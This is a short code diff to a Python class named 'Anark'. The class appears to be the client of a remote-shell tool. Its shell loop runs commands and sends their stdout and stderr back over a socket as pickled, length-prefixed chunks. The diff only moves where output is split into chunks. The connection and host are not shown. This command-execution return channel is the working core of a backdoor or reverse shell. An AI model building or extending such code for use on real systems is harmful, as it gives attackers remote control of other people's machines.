@@ -35,11 +35,7 @@ class Anark:
     def send_data(self, data: str):
         data = pickle.dumps(data)
         data = struct.pack('Q', len(data)) + data
-
-        i = 0
-        while i <= len(data):
-            self.sock.send(data[i:i+self.chunk])
-            i += self.chunk
+        self.sock.send(data)
 
     def shell(self):
         while True:
@@ -59,7 +55,10 @@ class Anark:
                 stdout = out.stdout.read() + out.stderr.read()
                 stdout = stdout.decode('utf-8')
 
-                self.send_data(stdout)
+                i = 0
+                while i < len(stdout):
+                    self.send_data(stdout[i:i+self.chunk])
+                    i += self.chunk
 
 
 if __name__ == "__main__":
